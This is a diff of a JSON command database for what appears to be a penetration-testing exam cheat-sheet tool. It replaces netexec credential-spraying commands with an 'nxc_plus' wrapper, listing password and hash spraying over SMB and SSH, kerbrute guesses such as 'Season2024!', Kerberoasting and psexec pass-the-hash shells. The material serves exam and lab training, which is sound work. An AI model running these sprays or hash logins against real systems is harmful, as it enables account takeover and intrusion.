@@ -12175,11 +12175,20 @@
     "env": "kali"
    },
    {
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' --spray",
+    "explanation": "Every password you found, across the other boxes, every protocol",
+    "section": "SPRAY",
+    "route": "Root",
+    "env": "kali"
+   },
+   {
     "cmd": "nxc ssh $ALL_IPS -u '<USER>' -p '<PASS>' --continue-on-success",
     "section": "SPRAY",
     "route": "Root",
-    "explanation": "Every password you found, across the other boxes",
-    "env": "kali"
+    "explanation": "Plain nxc, same spray over SSH",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "nxc_plus is missing or errors"
    }
   ],
   "expected": "id prints uid=0(root) for the root state, or a normal uid plus groups for the user state. sudo -n true prints nothing (passwordless sudo exists) or 'a password is required'.",
@@ -12413,8 +12422,13 @@
     "explanation": "With the user's own password now known (from a config, history or reuse), sudo -l often shows rules it hid before. Any entry goes to the GTFOBins card"
    },
    {
-    "cmd": "nxc ssh $ALL_IPS -u users.txt -p passwords.txt --continue-on-success",
-    "explanation": "Every user and password you have, against SSH on every standalone box. Build the two lists on the Loot page. Then go to Linux Privilege Escalation with whatever this turned up",
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -U ~/loot/local_users.txt -P ~/loot/passwords.txt --spray",
+    "env": "kali",
+    "explanation": "Every user and password you have, against every protocol on every standalone box. Loot → Download lists saves both to ~/loot/. Then go to Linux Privilege Escalation with whatever this turned up"
+   },
+   {
+    "cmd": "nxc ssh $ALL_IPS -u ~/loot/local_users.txt -p ~/loot/passwords.txt --continue-on-success",
+    "explanation": "Fallback: plain nxc if nxc_plus is missing or errors. SSH only",
     "env": "kali"
    }
   ],
@@ -15690,10 +15704,18 @@
     "explanation": "Start winPEAS as the user and read it against the Windows Privilege Escalation tab while the Kali steps below run. Services, scheduled tasks, AlwaysInstallElevated, unquoted paths"
    },
    {
-    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --spray",
     "explanation": "A user with no rights here can be local admin on the next host. Spray the account across the set before escalating anywhere",
     "section": "FROM KALI · domain user",
     "env": "kali"
+   },
+   {
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "Plain nxc, same spray",
+    "section": "FROM KALI · domain user",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "nxc_plus is missing or errors"
    },
    {
     "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
@@ -18431,10 +18453,18 @@
     "section": "NETWORK"
    },
    {
-    "cmd": "nxc smb $ALL_IPS -u '<USER>' -H '<NTHASH>' --local-auth --continue-on-success",
-    "explanation": "Password reuse on the other standalones: every local hash against the other standalone boxes as a local account. File each hit in Loot",
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -H '<NTHASH>' --spray",
+    "explanation": "Password reuse on the other standalones: every local hash against the other standalone boxes - nxc_plus runs the local pass itself. File each hit in Loot",
     "section": "SPRAY",
     "env": "kali"
+   },
+   {
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -H '<NTHASH>' --local-auth --continue-on-success",
+    "explanation": "Plain nxc, same spray",
+    "section": "SPRAY",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "nxc_plus is missing or errors"
    }
   ],
   "seeAlso": [
@@ -18902,10 +18932,18 @@
     "section": "NETWORK"
    },
    {
-    "cmd": "nxc ssh $ALL_IPS -u '<USER>' -p '<PASS>' --continue-on-success",
-    "explanation": "Move on: every password and every cracked hash across every other box before you start the next one from scratch. File each hit in Loot with the box it works on",
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' --spray",
+    "explanation": "Move on: every password and every cracked hash across every other box, every protocol (not just SSH), before you start the next one from scratch. File each hit in Loot",
     "section": "SPRAY",
     "env": "kali"
+   },
+   {
+    "cmd": "nxc ssh $ALL_IPS -u '<USER>' -p '<PASS>' --continue-on-success",
+    "explanation": "Plain nxc, same spray over SSH",
+    "section": "SPRAY",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "nxc_plus is missing or errors"
    },
    {
     "cmd": "ssh -i id_rsa '<USER>'@'<NEXT_IP>'",
@@ -19450,8 +19488,12 @@
   ],
   "commands": [
    {
-    "cmd": "nxc smb $ALL_IPS -u user -p 'password' -d domain.local --continue-on-success",
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --spray",
     "explanation": "Step one, the set in one line: where does this credential authenticate ([+]) and where is it local admin ((Pwn3d!))? $ALL_IPS is the assigned IPs only - never a /24 on the exam, that is outside scope"
+   },
+   {
+    "cmd": "nxc smb $ALL_IPS -u user -p 'password' -d domain.local --continue-on-success",
+    "explanation": "Fallback: plain nxc if nxc_plus is missing or errors. Same question over SMB only."
    },
    {
     "cmd": "nxc_plus -t $IP -u user -p 'password' -d domain.local",
@@ -19572,8 +19614,12 @@
     "explanation": "No door opened: see what the user can still read over SMB, then work this host like a standalone - the web app and every service on it, default credentials first, then a public exploit. The Web Attacks and Service Exploitation tabs are in this group"
    },
    {
-    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --spray",
     "explanation": "No door on this host? The same credential often opens the next one - every [+] on another host is a foothold there"
+   },
+   {
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "Fallback: plain nxc if nxc_plus is missing or errors."
    }
   ],
   "expected": "nxc prints [+] DOMAIN\\\\user:pass for a valid login and appends (Pwn3d!) on the protocol whose group the account is in; the matching shell step then lands a prompt on the host, and local.txt reads from the user's Desktop.",
@@ -21347,12 +21393,16 @@
   "description": "The 'New Cred Start' tab lands you here. Every credential — your given starting one AND every one you find later — runs the same short loop before you dig deeper: spray it, feed it to BloodHound, re-check the path to DA. Key point: an ordinary domain user reads MOST of the directory — users, groups, trusts and the ACLs on ordinary objects — but not reliably all of it. Attributes flagged confidential, objects inside restrictively-ACL'd OUs, and some security descriptors stay invisible to a low-privileged account, so an early graph is a partial map rather than the whole truth. Higher privileges improve more than sessions and local admins: they can also expose LAPS and GMSA password readability, confidential attributes and ACLs on protected objects, on top of the HasSession and AdminTo edges that genuinely do require local admin on each host. So re-collect after every privilege gain.",
   "commands": [
    {
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --spray",
+    "explanation": "Step 1. The new credential against every assigned host, every protocol, domain AND local pass in one run. (Pwn3d!) marks a host where this account is local admin"
+   },
+   {
     "cmd": "nxc smb $ALL_IPS -u user -p 'password' --continue-on-success",
-    "explanation": "Step 1. One account against every host in the subnet. (Pwn3d!) marks a host where this account is local admin"
+    "explanation": "Fallback: plain nxc if nxc_plus is missing or errors - the domain pass. (Pwn3d!) marks a host where this account is local admin"
    },
    {
     "cmd": "nxc smb $ALL_IPS -u user -p 'password' --local-auth --continue-on-success",
-    "explanation": "The SAME spray as a LOCAL account. A credential dumped from a host's SAM or LSA is almost always local, and the domain spray above will miss it entirely",
+    "explanation": "Fallback, the local pass: The SAME spray as a LOCAL account. A credential dumped from a host's SAM or LSA is almost always local, and the domain spray above will miss it entirely",
     "note": "A $SUBNET sweep reaches your whole assigned range; keep it to the hosts you were given."
    },
    {
@@ -21649,9 +21699,14 @@
     "explanation": "Read the domain password policy. Everything else on this card waits on this output"
    },
    {
-    "cmd": "nxc smb $DC_IP -u users.txt -p 'Password123!' -d domain.local --continue-on-success",
-    "explanation": "One password against every name in users.txt. --continue-on-success is required, or nxc stops at the first valid pair",
-    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
+    "cmd": "nxc_plus -t $DC_IP -U ~/loot/domain_users.txt -p '<PASS>' -d '<DOMAIN>' --spray",
+    "explanation": "The Active cred's password against every name in ~/loot/domain_users.txt - lockout-safe, one attempt per account per round. Pick a list pair in Active cred to spray the lists, or type a guess over <PASS>",
+    "note": "~/loot/domain_users.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u ~/loot/domain_users.txt -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "Fallback: plain nxc if nxc_plus is missing or errors. --continue-on-success is required, or nxc stops at the first valid pair",
+    "note": "~/loot/domain_users.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
    }
   ],
   "links": [
@@ -21727,19 +21782,24 @@
     "explanation": "Lockout threshold and observation window straight from the domain, before you spray anything"
    },
    {
-    "cmd": "nxc smb $DC_IP -u users.txt -p 'Season2024!' -d domain.local --continue-on-success",
+    "cmd": "nxc smb $DC_IP -u ~/loot/domain_users.txt -p 'Password123!' -d domain.local --continue-on-success",
+    "explanation": "No password to reuse yet? Spray a guess - Password123! first",
+    "note": "~/loot/domain_users.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u ~/loot/domain_users.txt -p 'Season2024!' -d domain.local --continue-on-success",
     "explanation": "Season plus year, a common corporate pattern",
-    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
+    "note": "~/loot/domain_users.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
    },
    {
-    "cmd": "nxc smb $DC_IP -u users.txt -p 'CompanyName1!' -d domain.local --continue-on-success",
+    "cmd": "nxc smb $DC_IP -u ~/loot/domain_users.txt -p 'CompanyName1!' -d domain.local --continue-on-success",
     "explanation": "Company name plus a digit, another common pattern",
-    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
+    "note": "~/loot/domain_users.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
    },
    {
-    "cmd": "kerbrute passwordspray -d domain.local users.txt 'Password123!' --dc $DC_IP",
+    "cmd": "kerbrute passwordspray -d domain.local ~/loot/domain_users.txt 'Password123!' --dc $DC_IP",
     "explanation": "Spray over Kerberos pre-authentication rather than SMB logons",
-    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
+    "note": "~/loot/domain_users.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
    }
   ],
   "priority": 1,
@@ -23395,8 +23455,12 @@
   ],
   "commands": [
    {
-    "cmd": "nxc smb $ALL_IPS -u user -p 'password' -d domain.local --continue-on-success",
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --spray",
     "explanation": "Spray every credential you just dumped across the assigned hosts — \"(Pwn3d!)\" tells you where the next foothold is"
+   },
+   {
+    "cmd": "nxc smb $ALL_IPS -u user -p 'password' -d domain.local --continue-on-success",
+    "explanation": "Fallback: plain nxc if nxc_plus is missing or errors."
    },
    {
     "cmd": "Re-collect BloodHound as the new identity and re-read the path to Domain Admin",
@@ -23460,13 +23524,17 @@
     "explanation": "Step three: every hash in the domain - DCSync from Kali, nothing written on the DC. Administrator's NT hash and krbtgt both come out of this"
    },
    {
-    "cmd": "nxc smb $ALL_IPS -u Administrator -H '<NTHASH>' -d '<DOMAIN>' --continue-on-success",
-    "explanation": "Step four: the domain Administrator hash across the whole set. Every (Pwn3d!) is a host whose proof.txt you can now take"
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -H '<NTHASH>' -d '<DOMAIN>' --spray",
+    "explanation": "Step four: the Domain Admin hash (set it as Active cred in Loot) across the whole set. Every (Pwn3d!) is a host whose proof.txt you can now take"
    }
   ],
   "alternatives": [
    {
-    "cmd": "impacket-psexec '<DOMAIN>'/Administrator@'<NEXT_IP>' -hashes :'<NTHASH>'",
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -H '<NTHASH>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "Step four if nxc_plus is missing or errors: plain nxc over SMB"
+   },
+   {
+    "cmd": "impacket-psexec '<DOMAIN>'/'<USER>'@'<NEXT_IP>' -hashes :'<NTHASH>'",
     "explanation": "Each remaining member server: SYSTEM shell with the hash, then its proof.txt and local.txt the same way. Set the IP per host"
    },
    {
@@ -27806,7 +27874,7 @@
     "explanation": "The same sweep with a credential - what it reaches, and the credentialed enumeration behind it"
    },
    {
-    "cmd": "nxc_plus -t $SUBNET -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --spray --creds-file creds.tsv",
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --spray --creds-file creds.tsv",
     "explanation": "Lockout-safe spray across the set: one attempt per account per round; valid pairs appended to a TSV"
    },
    {
@@ -27824,11 +27892,7 @@
     "explanation": "Skip the nmap stage when you already have the scan"
    },
    {
-    "cmd": "nxc_plus -t $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --full",
-    "explanation": "Everything, including the slow modules"
-   },
-   {
-    "cmd": "nxc_plus -t targets.txt -u users.txt -p passwords.txt --spray --spray-delay 30",
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -U ~/loot/domain_users.txt -P ~/loot/passwords.txt --spray --spray-delay 30",
     "explanation": "Lists on both sides with a delay between rounds for a strict lockout policy"
    },
    {
